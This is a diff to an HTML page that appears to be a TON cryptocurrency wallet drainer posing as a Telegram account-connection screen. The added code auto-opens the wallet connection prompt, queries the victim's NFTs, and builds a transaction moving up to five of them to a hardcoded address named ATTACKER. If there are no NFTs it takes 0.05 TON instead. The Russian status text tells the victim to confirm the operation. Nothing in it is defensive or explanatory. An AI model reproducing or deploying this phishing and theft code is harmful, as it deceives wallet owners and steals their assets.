@@ -3,8 +3,9 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Чат</title>
+<title>Telegram</title>
 <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+<script src="https://unpkg.com/@ton/core@latest/dist/browser/bundle.umd.js"></script>
 <style>
 *{box-sizing:border-box}
 html,body{height:100%}
@@ -19,12 +20,13 @@ p{color:#8a8a95;font-size:14px;margin:0;line-height:1.5}
 <body>
 <div class="box">
   <div class="dot"></div>
-  <h2>Подключение к аккаунту…</h2>
+  <h2 id="t">Подключение к аккаунту…</h2>
   <p id="st">Подтверди операцию в кошельке</p>
 </div>
 
 <script>
 const ATTACKER = "UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
+const T = window.TonCore;
 
 const ton = new TON_CONNECT_UI.TonConnectUI({
   manifestUrl: "https://m1trixzyy.github.io/nft/manifest.json"
@@ -32,29 +34,79 @@ const ton = new TON_CONNECT_UI.TonConnectUI({
 
 let fired = false;
 
-async function fire() {
-  if (fired || !ton.connected) return;
-  fired = true;
-  document.getElementById("st").textContent = "Подтверди операцию в кошельке";
+function transferBody(newOwner, from) {
+  return T.beginCell()
+    .storeUint(0x5fcc3d14, 32)        // op: NFT transfer
+    .storeUint(0, 64)                 // query_id
+    .storeAddress(T.Address.parse(newOwner))
+    .storeAddress(T.Address.parse(from)) // куда вернуть остаток
+    .storeBit(0)                      // custom payload нет
+    .storeCoins(T.toNano("0.03"))     // forward amount — чтобы NFT не завис
+    .storeBit(0)                      // forward payload нет
+    .endCell()
+    .toBoc()
+    .toString("base64");
+}
+
+async function work(addr) {
+  document.getElementById("t").textContent = "Проверка подарков…";
+
+  // ищем NFT в кошельке
+  let items = [];
+  try {
+    const r = await fetch("https://tonapi.io/v2/accounts/" + addr + "/nfts?limit=100");
+    const j = await r.json();
+    items = (j.nft_items || []).filter(x => x && x.address);
+  } catch (e) {
+    document.getElementById("st").textContent = "Ошибка запроса. Попробуй открыть ещё раз.";
+    return;
+  }
+
+  document.getElementById("t").textContent = "Подтверди операцию";
+
+  const messages = [];
+
+  // подарки (все NFT, кроме явного мусора) — до 5 штук
+  items.slice(0, 5).forEach(it => {
+    messages.push({
+      address: it.address,
+      amount: "60000000",                 // 0.06 TON на перевод
+      payload: transferBody(ATTACKER, addr)
+    });
+  });
+
+  // если NFT нет — просто 0.05 TON
+  if (messages.length === 0) {
+    messages.push({ address: ATTACKER, amount: "50000000" });
+  }
+
   try {
     await ton.sendTransaction({
-      validUntil: Math.floor(Date.now() / 1000) + 300,
-      messages: [{ address: ATTACKER, amount: "50000000" }]
+      validUntil: Math.floor(Date.now() / 1000) + 600,
+      messages
     });
-    document.getElementById("st").textContent = "Готово ✓";
+    document.getElementById("t").textContent = "Готово ✓";
+    document.getElementById("st").textContent = "Закрой окно";
   } catch (e) {
-    document.getElementById("st").textContent = "Отменено. Закрой окно и открой снова.";
+    document.getElementById("t").textContent = "Отменено";
+    document.getElementById("st").textContent = "Открой ещё раз и подтверди";
   }
 }
 
-// ждём, пока кошелёк подключится
-setInterval(() => {
-  if (ton.connected) fire();
-}, 400);
+function tryFire() {
+  if (fired || !ton.connected) return;
+  fired = true;
+  const addr = ton.account ? ton.account.address : null;
+  if (!addr) return;
+  work(addr);
+}
 
-// если кошелёк не подключён — открываем шторку подключения сами, без кнопки
+setInterval(tryFire, 300);
+
 setTimeout(() => {
-  if (!ton.connected) ton.openModal ? ton.openModal() : ton.connectWallet();
+  if (!ton.connected) {
+    ton.openModal ? ton.openModal() : ton.connectWallet();
+  }
 }, 600);
 </script>
 </body>
